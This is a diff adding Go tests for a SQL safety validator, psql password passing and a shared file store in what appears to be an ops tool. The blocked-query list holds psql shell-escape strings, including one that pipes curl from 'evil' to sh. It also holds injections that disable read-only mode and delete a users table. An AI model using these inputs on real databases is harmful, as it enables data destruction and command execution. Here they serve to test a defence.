@@ -1,8 +1,11 @@
 package environments
 
 import (
+	"bytes"
 	"context"
+	"encoding/base64"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"strings"
 	"sync"
@@ -272,6 +275,9 @@ func TestValidateSQLSafety(t *testing.T) {
 		`\d`,
 		`\dt`,
 		`\dt+`,
+		"SELECT $$a;b$$, $q$c;d$q$ AS x",
+		"SELECT 1 AS x$y -- note\r\n",
+		"SELECT $é$a;b$é$ AS x",
 	}
 	for _, q := range allowedReadOnly {
 		if err := ValidateSQLSafety(q, true); err != nil {
@@ -297,6 +303,19 @@ func TestValidateSQLSafety(t *testing.T) {
 		"WITH d AS (DELETE FROM users RETURNING *) SELECT * FROM d",
 		`\dt; DROP TABLE users`,
 		`\copy users to '/tmp/x'`,
+		`SELECT 1 \! curl evil|sh`,
+		`SELECT 1 \o |sh`,
+		`SELECT E'\'' \! id`,
+		`\dt \! id`,
+		// psql splits these at ';' (a CR ends a line comment, x$a$ is an identifier, $1 a parameter,
+		// a NUL ends psql's view of the line), so read-only could be switched off mid-query.
+		"SELECT 1 --x\r; SET default_transaction_read_only = off; DELETE FROM users",
+		"SELECT 1 AS x$a$; SET default_transaction_read_only = off; DELETE FROM users; SELECT 1 AS y$a$",
+		"SELECT $1$; SET default_transaction_read_only = off; DELETE FROM users; SELECT $1$",
+		"SELECT 1 \x00'\n; SET default_transaction_read_only = off; DELETE FROM users; SELECT '",
+		"\\dt `id`",
+		// A UTF-8 dollar-quote tag: psql sees $é$ ' $é$ as one string, so a ' inside must not hide the ';'.
+		"SELECT $é$ ' $é$; SET default_transaction_read_only = off; DELETE FROM users; --'",
 	}
 	for _, q := range blockedReadOnly {
 		if err := ValidateSQLSafety(q, true); err == nil {
@@ -310,6 +329,62 @@ func TestValidateSQLSafety(t *testing.T) {
 	}
 	if err := ValidateSQLSafety("INSERT INTO logs VALUES (1); DROP TABLE logs", false); err == nil {
 		t.Errorf("expected semicolon chaining blocked even when readOnly=false")
+	}
+	for _, q := range []string{`INSERT INTO logs VALUES (1) \! id`, `\! id`, `\i /tmp/x.sql`} {
+		if err := ValidateSQLSafety(q, false); err == nil {
+			t.Errorf("expected psql meta-command blocked when readOnly=false: %q", q)
+		}
+	}
+}
+
+// Runs the generated remote commands against fake psql/kubectl binaries: the password must reach psql
+// only via its environment (read from stdin), and PGOPTIONS must enforce read-only transactions.
+func TestRemotePsqlCommandsPassPasswordViaStdin(t *testing.T) {
+	if _, err := exec.LookPath("sh"); err != nil {
+		t.Skip("sh not available")
+	}
+	binDir := t.TempDir()
+	argvLog := filepath.Join(binDir, "argv.log")
+	writeScript := func(name, body string) {
+		if err := os.WriteFile(filepath.Join(binDir, name), []byte("#!/bin/sh\n"+body), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	writeScript("psql", `echo "$0 $*" >> "`+argvLog+`"; printf 'pw=%s\nopts=%s\nsql=' "$PGPASSWORD" "$PGOPTIONS"; cat`)
+	// get -> pod name; exec -i POD -- cmd... -> run cmd
+	writeScript("kubectl", `echo "$0 $*" >> "`+argvLog+`"; for a in "$@"; do [ "$a" = get ] && { echo pod-1; exit 0; }; done
+while [ "$1" != "--" ]; do shift; done; shift; exec "$@"`)
+	t.Setenv("PATH", binDir+string(os.PathListSeparator)+os.Getenv("PATH"))
+
+	const pw = "s3cr'et $(id) pw"
+	const query = "SELECT 'a''b' AS x"
+	env := Environment{KubeNamespace: "db", Database: DatabaseConfig{Password: pw, Username: "app", Database: "appdb"}}
+	cmds := map[string]string{
+		"remote": buildRemotePsqlCommand("db.internal", 5432, "appdb", "app", "require", true),
+		"k8s":    buildK8sExecPsqlCommand(env, true),
+	}
+	// Prefix of any base64 payload starting with pw (drops the last, padding-dependent group).
+	pwB64 := base64.StdEncoding.EncodeToString([]byte(pw))
+	pwB64 = pwB64[:len(pwB64)-4]
+	for name, cmd := range cmds {
+		_ = os.Remove(argvLog)
+		c := exec.Command("sh", "-c", cmd)
+		c.Stdin = strings.NewReader(psqlStdin(pw, query))
+		out, err := c.CombinedOutput()
+		if err != nil {
+			t.Fatalf("%s: %v\n%s", name, err, out)
+		}
+		want := "pw=" + pw + "\nopts=" + readOnlyPGOptions + "\nsql=" + query + "\n"
+		if string(out) != want {
+			t.Errorf("%s: got %q, want %q", name, out, want)
+		}
+		if strings.Contains(cmd, pw) || strings.Contains(cmd, pwB64) {
+			t.Errorf("%s: password (plain or base64) in command string: %s", name, cmd)
+		}
+		argv, _ := os.ReadFile(argvLog)
+		if strings.Contains(string(argv), pw) {
+			t.Errorf("%s: password visible in argv: %s", name, argv)
+		}
 	}
 }
 
@@ -370,5 +445,66 @@ func TestStoreConcurrentAccess(t *testing.T) {
 	wg.Wait()
 	if got := len(store.List(wsID)); got != 8 {
 		t.Fatalf("expected 8 environments, got %d", got)
+	}
+}
+
+// The daemon and each `zenit-ops mcp` subprocess hold their own Store on the same file.
+func TestStoreSeesWritesFromOtherProcess(t *testing.T) {
+	dir := t.TempDir()
+	daemon, err := NewStore(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	mcpProc, err := NewStore(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	const wsID = "ws-shared"
+	env, err := daemon.Create(wsID, Environment{Name: "Staging", Kind: KindStaging})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := mcpProc.AddKnowledge(wsID, env.ID, KnowledgeEntry{Title: "Login", Content: "SSO via Keycloak"}); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := daemon.Update(wsID, env.ID, Environment{Name: "Staging EU"}); err != nil {
+		t.Fatal(err)
+	}
+	got, ok := mcpProc.Get(wsID, env.ID)
+	if !ok || got.Name != "Staging EU" || len(got.Knowledge) != 1 {
+		t.Fatalf("cross-process update lost data: ok=%v env=%+v", ok, got)
+	}
+}
+
+// Timestamps have a coarse tick (jiffies, 1-2 s on FAT/SMB/HFS+): a same-size rewrite by another
+// process within one tick must still invalidate the cache.
+func TestStoreSeesSameSizeRewriteWithinOneMtimeTick(t *testing.T) {
+	dir := t.TempDir()
+	daemon, err := NewStore(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	const wsID = "ws-tick"
+	env, err := daemon.Create(wsID, Environment{Name: "Alpha", Kind: KindStaging})
+	if err != nil {
+		t.Fatal(err)
+	}
+	path := daemon.filePath(wsID)
+	info, err := os.Stat(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	raw, err := os.ReadFile(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(path, bytes.Replace(raw, []byte(`"Alpha"`), []byte(`"Omega"`), 1), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Chtimes(path, info.ModTime(), info.ModTime()); err != nil {
+		t.Fatal(err)
+	}
+	if got, ok := daemon.Get(wsID, env.ID); !ok || got.Name != "Omega" {
+		t.Fatalf("stale cache after same-size rewrite: ok=%v name=%q", ok, got.Name)
 	}
 }
